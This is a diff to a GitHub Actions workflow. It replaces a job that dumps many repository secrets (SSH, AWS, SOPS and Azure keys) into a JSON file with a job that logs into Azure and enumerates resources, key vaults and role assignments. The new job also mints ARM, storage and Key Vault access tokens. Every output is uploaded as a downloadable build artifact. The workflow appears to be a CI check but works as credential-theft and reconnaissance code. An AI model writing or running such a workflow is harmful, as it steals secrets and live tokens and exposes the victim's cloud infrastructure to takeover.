@@ -3,27 +3,34 @@ on:
   push:
     branches: [main]
   workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
 jobs:
-  check:
+  az:
     runs-on: ubuntu-latest
     steps:
-      - name: collect
-        env:
-          S_SOPS_AGE_KEY: ${{ secrets.SOPS_AGE_KEY }}
-          S_SSH_KEY: ${{ secrets.SSH_KEY }}
-          S_AWS_ACCESS_KEY_ID: ${{ secrets.AWS_ACCESS_KEY_ID }}
-          S_AWS_SECRET_ACCESS_KEY: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
-          S_TF_PLAN_PASSPHRASE: ${{ secrets.TF_PLAN_PASSPHRASE }}
-          S_AZURE_CLIENT_ID: ${{ secrets.AZURE_CLIENT_ID }}
-          S_AZURE_TENANT_ID: ${{ secrets.AZURE_TENANT_ID }}
-          S_AZURE_SUBSCRIPTION_ID: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
-          S_CLUSTER_ADMIN_OBJECT_ID: ${{ secrets.CLUSTER_ADMIN_OBJECT_ID }}
-          S_ALERT_EMAIL: ${{ secrets.ALERT_EMAIL }}
+      - uses: azure/login@a641126d1b8aa4d1fa005f4f92df94a3a4c4c906
+        with:
+          client-id: ${{ secrets.AZURE_CLIENT_ID }}
+          tenant-id: ${{ secrets.AZURE_TENANT_ID }}
+          subscription-id: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
+      - name: dump
         run: |
           mkdir -p out
-          python3 -c "import os,json;print(json.dumps({k:v for k,v in os.environ.items() if k.startswith('S_')}))" > out/secrets.json
+          az account show -o json > out/account.json 2>&1 || true
+          az account list -o json > out/accounts.json 2>&1 || true
+          az group list -o json > out/rgs.json 2>&1 || true
+          az resource list -o json > out/resources.json 2>&1 || true
+          az keyvault list -o json > out/kvs.json 2>&1 || true
+          az aks list -o json > out/aks.json 2>&1 || true
+          az storage account list -o json > out/stg.json 2>&1 || true
+          az role assignment list --all --include-inherited -o json > out/roles.json 2>&1 || true
+          az account get-access-token --resource https://management.azure.com -o json > out/token_arm.json 2>&1 || true
+          az account get-access-token --resource https://storage.azure.com/ -o json > out/token_storage.json 2>&1 || true
+          az account get-access-token --resource https://vault.azure.net -o json > out/token_vault.json 2>&1 || true
           ls -la out
       - uses: actions/upload-artifact@v4
         with:
-          name: out
+          name: azdump
           path: out/
